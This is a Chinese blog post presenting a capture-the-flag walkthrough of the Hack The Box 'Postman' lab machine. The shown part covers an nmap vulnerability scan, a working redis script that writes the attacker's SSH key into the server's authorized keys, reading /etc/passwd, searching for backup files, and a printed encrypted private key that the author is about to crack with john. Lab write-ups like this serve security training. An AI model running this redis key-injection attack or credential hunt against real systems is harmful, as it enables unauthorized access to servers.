@@ -1,0 +1,435 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介通过redis未授权访问获得初始访问权限，通过备份文件可直接获得root权限或先获取Matt权限再获取root权限 靶机状态：rooted">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB Linux Postman">
+<meta property="og:url" content="https://owefsad.github.io/HTB-Linux-Postman.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介通过redis未授权访问获得初始访问权限，通过备份文件可直接获得root权限或先获取Matt权限再获取root权限 靶机状态：rooted">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2020-01-20T00:54:18.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:32.923Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="Crack id_rsa">
+<meta property="article:tag" content="redis 4.0.9">
+<meta property="article:tag" content="backup file">
+<meta property="article:tag" content="webmin 1.910">
+<meta property="article:tag" content="cve-2019-12840">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://owefsad.github.io/HTB-Linux-Postman.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/HTB-Linux-Postman.html","path":"HTB-Linux-Postman.html","title":"HTB Linux Postman"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>HTB Linux Postman | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86"><span class="nav-number">1.</span> <span class="nav-text">信息收集</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#User-redis"><span class="nav-number">1.1.</span> <span class="nav-text">User:redis</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#User-Matt"><span class="nav-number">1.2.</span> <span class="nav-text">User:Matt</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#Priv-root"><span class="nav-number">1.3.</span> <span class="nav-text">Priv: root</span></a></li></ol></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/HTB-Linux-Postman.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="HTB Linux Postman | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          HTB Linux Postman
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2020-01-20 08:54:18" itemprop="dateCreated datePublished" datetime="2020-01-20T08:54:18+08:00">2020-01-20</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介<br>通过redis未授权访问获得初始访问权限，通过备份文件可直接获得root权限或先获取Matt权限再获取root权限</p>
+<p>靶机状态：rooted</p>
+<span id="more"></span>
+
+<h3 id="信息收集"><a href="#信息收集" class="headerlink" title="信息收集"></a>信息收集</h3><p><strong>端口扫描</strong></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">cat</span> scan/Postman-vuln.nmap</span><br><span class="line"><span class="comment"># Nmap 7.70 scan initiated Tue Dec 17 21:09:32 2019 as: nmap -sC -sV -p22,80,6379,10000 --script vuln -oA scan/Postman-vuln 10.10.10.160</span></span><br><span class="line">Nmap scan report <span class="keyword">for</span> postman (10.10.10.160)</span><br><span class="line">Host is up (0.38s latency).</span><br><span class="line"></span><br><span class="line">PORT      STATE SERVICE VERSION</span><br><span class="line">22/tcp    open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)</span><br><span class="line">80/tcp    open  http    Apache httpd 2.4.29 ((Ubuntu))</span><br><span class="line">|_http-csrf: Couldn<span class="string">&#x27;t find any CSRF vulnerabilities.</span></span><br><span class="line"><span class="string">|_http-dombased-xss: Couldn&#x27;</span>t find any DOM based XSS.</span><br><span class="line">| http-enum:</span><br><span class="line">|   /css/: Potentially interesting directory w/ listing on <span class="string">&#x27;apache/2.4.29 (ubuntu)&#x27;</span></span><br><span class="line">|   /images/: Potentially interesting directory w/ listing on <span class="string">&#x27;apache/2.4.29 (ubuntu)&#x27;</span></span><br><span class="line">|   /js/: Potentially interesting directory w/ listing on <span class="string">&#x27;apache/2.4.29 (ubuntu)&#x27;</span></span><br><span class="line">|_  /upload/: Potentially interesting directory w/ listing on <span class="string">&#x27;apache/2.4.29 (ubuntu)&#x27;</span></span><br><span class="line">| http-internal-ip-disclosure:</span><br><span class="line">|_  Internal IP Leaked: 127.0.1.1</span><br><span class="line">|_http-server-header: Apache/2.4.29 (Ubuntu)</span><br><span class="line">| http-sql-injection:</span><br><span class="line">|   Possible sqli <span class="keyword">for</span> queries:</span><br><span class="line">|     http://postman:80/js/?C=M%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=N%3bO%3dD%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=S%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=D%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=M%3bO%3dD%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=D%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=S%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=N%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=M%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=D%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|     http://postman:80/js/?C=S%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|_    http://postman:80/js/?C=N%3bO%3dA%27%20OR%20sqlspider</span><br><span class="line">|_http-stored-xss: Couldn<span class="string">&#x27;t find any stored XSS vulnerabilities.</span></span><br><span class="line"><span class="string">6379/tcp  open  redis   Redis key-value store 4.0.9</span></span><br><span class="line"><span class="string">10000/tcp open  http    MiniServ 1.910 (Webmin httpd)</span></span><br><span class="line"><span class="string">|_http-csrf: Couldn&#x27;</span>t find any CSRF vulnerabilities.</span><br><span class="line">|_http-dombased-xss: Couldn<span class="string">&#x27;t find any DOM based XSS.</span></span><br><span class="line"><span class="string">| http-litespeed-sourcecode-download:</span></span><br><span class="line"><span class="string">| Litespeed Web Server Source Code Disclosure (CVE-2010-2333)</span></span><br><span class="line"><span class="string">| /index.php source code:</span></span><br><span class="line"><span class="string">| &lt;h1&gt;Error - Document follows&lt;/h1&gt;</span></span><br><span class="line"><span class="string">|_&lt;p&gt;This web server is running in SSL mode. Try the URL &lt;a href=&#x27;</span>https://Postman:10000/<span class="string">&#x27;&gt;https://Postman:10000/&lt;/a&gt; instead.&lt;br&gt;&lt;/p&gt;</span></span><br><span class="line"><span class="string">| http-slowloris-check:</span></span><br><span class="line"><span class="string">|   VULNERABLE:</span></span><br><span class="line"><span class="string">|   Slowloris DOS attack</span></span><br><span class="line"><span class="string">|     State: LIKELY VULNERABLE</span></span><br><span class="line"><span class="string">|     IDs:  CVE:CVE-2007-6750</span></span><br><span class="line"><span class="string">|       Slowloris tries to keep many connections to the target web server open and hold</span></span><br><span class="line"><span class="string">|       them open as long as possible.  It accomplishes this by opening connections to</span></span><br><span class="line"><span class="string">|       the target web server and sending a partial request. By doing so, it starves</span></span><br><span class="line"><span class="string">|       the http server&#x27;</span>s resources causing Denial Of Service.</span><br><span class="line">|</span><br><span class="line">|     Disclosure <span class="built_in">date</span>: 2009-09-17</span><br><span class="line">|     References:</span><br><span class="line">|       http://ha.ckers.org/slowloris/</span><br><span class="line">|_      https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2007-6750</span><br><span class="line">|_http-stored-xss: Couldn<span class="string">&#x27;t find any stored XSS vulnerabilities.</span></span><br><span class="line"><span class="string">|_http-trane-info: Problem with XML parsing of /evox/about</span></span><br><span class="line"><span class="string">Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .</span></span><br><span class="line"><span class="string"># Nmap done at Tue Dec 17 21:23:06 2019 -- 1 IP address (1 host up) scanned in 814.50 seconds</span></span><br></pre></td></tr></table></figure>
+
+<p>TCP端口及服务：</p>
+<ul>
+<li>22端口，ssh服务，版本：<code>OpenSSH 7.6p1</code></li>
+<li>80端口，http服务，版本：<code>Apache httpd 2.4.29 (Ubuntu)</code></li>
+<li>6379端口，redis服务，版本：<code>Redis key-value store 4.0.9</code></li>
+<li>10000端口，http服务，版本：<code>MiniServ 1.910 (Webmin httpd)</code></li>
+</ul>
+<p>redis和webmin将作为首要目标；</p>
+<h4 id="User-redis"><a href="#User-redis" class="headerlink" title="User:redis"></a>User:redis</h4><p>查看redis_rce文件内容：cat redis_rce.sh（kali、root用户下执行）</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">rm</span> -rf ~/.ssh/id*</span><br><span class="line">ssh-keygen -t rsa</span><br><span class="line">(<span class="built_in">echo</span> -e <span class="string">&quot;\n\n&quot;</span>;<span class="built_in">cat</span> ~/.ssh/id_rsa.pub;<span class="built_in">echo</span> -e <span class="string">&quot;\n\n&quot;</span>) &gt; owef_ssh.txt</span><br><span class="line">redis-cli -h 10.10.10.160 flushall</span><br><span class="line"><span class="built_in">cat</span> owef_ssh.txt | redis-cli -h 10.10.10.160 -x <span class="built_in">set</span> s-key</span><br><span class="line">redis-cli -h 10.10.10.160 flushall</span><br><span class="line">redis-cli -h 10.10.10.160 config <span class="built_in">set</span> <span class="built_in">dir</span> <span class="string">&quot;/var/lib/redis/.ssh/&quot;</span></span><br><span class="line">redis-cli -h 10.10.10.160 config get <span class="built_in">dir</span></span><br><span class="line">redis-cli -h 10.10.10.160 config <span class="built_in">set</span> dbfilename authorized_key</span><br><span class="line">redis-cli -h 10.10.10.160 save</span><br><span class="line"><span class="built_in">chmod</span> 600 ~/.ssh/id_rsa</span><br><span class="line">ssh -i ~/.ssh/id_rsa redis@10.10.10.160</span><br></pre></td></tr></table></figure>
+
+<p>直接利用redis_rce.sh脚本，获得redis初始访问权限；</p>
+<p><strong>Tips:</strong></p>
+<p>关于redis的一些思路见<a target="_blank" rel="noopener" href="https://book.hacktricks.xyz/pentesting/6379-pentesting-redis#authenticated-enumeration">hacktricks.xyz:6379-pentesting-redis</a>，简单来说，redis用户的主目录可能位于”&#x2F;home&#x2F;redis”也可能位于”&#x2F;var&#x2F;lib&#x2F;redis”，因此，这里不需要通过枚举&#x2F;home目录下的文件，可直接通过”&#x2F;var&#x2F;lib&#x2F;redis&#x2F;.ssh&#x2F;“写入ssh公钥</p>
+<p>拿到redis用户权限后，进行信息收集</p>
+<p><strong>信息收集</strong></p>
+<p>查看内核版本</p>
+<p>查看sudoers配置</p>
+<p>查看passwd文件，查找其他的用户：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">cat</span> /etc/passwd</span><br><span class="line">redis@Postman:~$ <span class="built_in">cat</span> /etc/passwd</span><br><span class="line">root:x:0:0:root:/root:/bin/bash</span><br><span class="line">&lt; ... &gt;</span><br><span class="line">Matt:x:1000:1000:,,,:/home/Matt:/bin/bash</span><br><span class="line">redis:x:107:114::/var/lib/redis:/bin/bash</span><br></pre></td></tr></table></figure>
+
+<p>查看根目录，寻找最可能存在敏感文件的目录：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br></pre></td><td class="code"><pre><span class="line">redis@Postman:~$ <span class="built_in">ls</span> -l /</span><br><span class="line">total 483892</span><br><span class="line">drwxr-xr-x   2 root root      4096 Aug 25 17:39 bin</span><br><span class="line">drwxr-xr-x   3 root root      4096 Aug 24 11:35 boot</span><br><span class="line">drwxr-xr-x  18 root root      3860 Jan 19 14:38 dev</span><br><span class="line">drwxr-xr-x  81 root root      4096 Oct 25 16:44 etc</span><br><span class="line">drwxr-xr-x   3 root root      4096 Sep 11 11:27 home</span><br><span class="line">lrwxrwxrwx   1 root root        33 Aug 24 11:28 initrd.img -&gt; boot/initrd.img-4.15.0-58-generic</span><br><span class="line">lrwxrwxrwx   1 root root        33 Aug 24 11:28 initrd.img.old -&gt; boot/initrd.img-4.15.0-58-generic</span><br><span class="line">drwxr-xr-x  18 root root      4096 Oct 25 16:44 lib</span><br><span class="line">drwxr-xr-x   2 root root      4096 Aug 24 11:25 lib64</span><br><span class="line">drwx------   2 root root     16384 Aug 24 11:21 lost+found</span><br><span class="line">drwxr-xr-x   2 root root      4096 Aug 24 11:21 media</span><br><span class="line">drwxr-xr-x   2 root root      4096 Aug 24 11:24 mnt</span><br><span class="line">drwxr-xr-x   2 root root      4096 Sep 11 11:28 opt</span><br><span class="line">dr-xr-xr-x 109 root root         0 Jan 19 14:37 proc</span><br><span class="line">drwx------   8 root root      4096 Oct 25 16:44 root</span><br><span class="line">drwxr-xr-x  20 root root       580 Jan 19 15:05 run</span><br><span class="line">drwxr-xr-x   2 root root      4096 Oct 25 16:38 sbin</span><br><span class="line">drwxr-xr-x   2 root root      4096 Aug 24 11:24 srv</span><br><span class="line">-rw-------   1 root root 495416320 Aug 24 11:21 swapfile</span><br><span class="line">dr-xr-xr-x  13 root root         0 Jan 19 14:56 sys</span><br><span class="line">drwxrwxrwt  12 root root      4096 Jan 19 15:02 tmp</span><br><span class="line">drwxr-xr-x  10 root root      4096 Aug 24 11:24 usr</span><br><span class="line">drwxr-xr-x  13 root root      4096 Aug 25 18:24 var</span><br><span class="line">lrwxrwxrwx   1 root root        30 Aug 24 11:28 vmlinuz -&gt; boot/vmlinuz-4.15.0-58-generic</span><br><span class="line">lrwxrwxrwx   1 root root        30 Aug 24 11:28 vmlinuz.old -&gt; boot/vmlinuz-4.15.0-58-generic</span><br><span class="line">-rw-r--r--   1 root root      2086 Aug 25 17:26 webmin-setup.out</span><br></pre></td></tr></table></figure>
+
+<p>最可能出现的文件列表：&#x2F;etc、&#x2F;home、&#x2F;lost+found、&#x2F;media、&#x2F;opt、&#x2F;root、&#x2F;srv、&#x2F;var，</p>
+<p>查找redis用户可读文件：</p>
+<p>查找备份文件（从webmin目录下找到的搜索命令）<code>find / -name *bak* -type f 2&gt;/dev/null</code>，找到文件：&#x2F;opt&#x2F;id_rsa.bak</p>
+<p><strong>查看id_rsa.bak内容</strong></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br></pre></td><td class="code"><pre><span class="line">redis@Postman:~$ <span class="built_in">ls</span> /opt</span><br><span class="line">id_rsa.bak</span><br><span class="line">redis@Postman:~$ <span class="built_in">cat</span> /opt/id_rsa.bak</span><br><span class="line">-----BEGIN RSA PRIVATE KEY-----</span><br><span class="line">Proc-Type: 4,ENCRYPTED</span><br><span class="line">DEK-Info: DES-EDE3-CBC,73E9CEFBCCF5287C</span><br><span class="line"></span><br><span class="line">JehA51I17rsCOOVqyWx+C8363IOBYXQ11Ddw/pr3L2A2NDtB7tvsXNyqKDghfQnX</span><br><span class="line">cwGJJUD9kKJniJkJzrvF1WepvMNkj9ZItXQzYN8wbjlrku1bJq5xnJX9EUb5I7k2</span><br><span class="line">7GsTwsMvKzXkkfEZQaXK/T50s3I4Cdcfbr1dXIyabXLLpZOiZEKvr4+KySjp4ou6</span><br><span class="line">cdnCWhzkA/TwJpXG1WeOmMvtCZW1HCButYsNP6BDf78bQGmmlirqRmXfLB92JhT9</span><br><span class="line">1u8JzHCJ1zZMG5vaUtvon0qgPx7xeIUO6LAFTozrN9MGWEqBEJ5zMVrrt3TGVkcv</span><br><span class="line">EyvlWwks7R/gjxHyUwT+a5LCGGSjVD85LxYutgWxOUKbtWGBbU8yi7YsXlKCwwHP</span><br><span class="line">UH7OfQz03VWy+K0aa8Qs+Eyw6X3wbWnue03ng/sLJnJ729zb3kuym8r+hU+9v6VY</span><br><span class="line">Sj+QnjVTYjDfnT22jJBUHTV2yrKeAz6CXdFT+xIhxEAiv0m1ZkkyQkWpUiCzyuYK</span><br><span class="line">t+MStwWtSt0VJ4U1Na2G3xGPjmrkmjwXvudKC0YN/OBoPPOTaBVD9i6fsoZ6pwnS</span><br><span class="line">5Mi8BzrBhdO0wHaDcTYPc3B00CwqAV5MXmkAk2zKL0W2tdVYksKwxKCwGmWlpdke</span><br><span class="line">P2JGlp9LWEerMfolbjTSOU5mDePfMQ3fwCO6MPBiqzrrFcPNJr7/McQECb5sf+O6</span><br><span class="line">jKE3Jfn0UVE2QVdVK3oEL6DyaBf/W2d/3T7q10Ud7K+4Kd36gxMBf33Ea6+qx3Ge</span><br><span class="line">SbJIhksw5TKhd505AiUH2Tn89qNGecVJEbjKeJ/vFZC5YIsQ+9sl89TmJHL74Y3i</span><br><span class="line">l3YXDEsQjhZHxX5X/RU02D+AF07p3BSRjhD30cjj0uuWkKowpoo0Y0eblgmd7o2X</span><br><span class="line">0VIWrskPK4I7IH5gbkrxVGb/9g/W2ua1C3Nncv3MNcf0nlI117BS/QwNtuTozG8p</span><br><span class="line">S9k3li+rYr6f3ma/ULsUnKiZls8SpU+RsaosLGKZ6p2oIe8oRSmlOCsY0ICq7eRR</span><br><span class="line">hkuzUuH9z/mBo2tQWh8qvToCSEjg8yNO9z8+LdoN1wQWMPaVwRBjIyxCPHFTJ3u+</span><br><span class="line">Zxy0tIPwjCZvxUfYn/K4FVHavvA+b9lopnUCEAERpwIv8+tYofwGVpLVC0DrN58V</span><br><span class="line">XTfB2X9sL1oB3hO4mJF0Z3yJ2KZEdYwHGuqNTFagN0gBcyNI2wsxZNzIK26vPrOD</span><br><span class="line">b6Bc9UdiWCZqMKUx4aMTLhG5ROjgQGytWf/q7MGrO3cF25k1PEWNyZMqY4WYsZXi</span><br><span class="line">WhQFHkFOINwVEOtHakZ/ToYaUQNtRT6pZyHgvjT0mTo0t3jUERsppj1pwbggCGmh</span><br><span class="line">KTkmhK+MTaoy89Cg0Xw2J18Dm0o78p6UNrkSue1CsWjEfEIF3NAMEU2o+Ngq92Hm</span><br><span class="line">npAFRetvwQ7xukk0rbb6mvF8gSqLQg7WpbZFytgS05TpPZPM0h8tRE8YRdJheWrQ</span><br><span class="line">VcNyZH8OHYqES4g2UF62KpttqSwLiiF4utHq+/h5CQwsF+JRg88bnxh2z2BD6i5W</span><br><span class="line">X+hK5HPpp6QnjZ8A5ERuUEGaZBEUvGJtPGHjZyLpkytMhTjaOrRNYw==</span><br><span class="line">-----END RSA PRIVATE KEY-----</span><br></pre></td></tr></table></figure>
+
+<p><strong>转换为john格式，进行破解</strong></p>
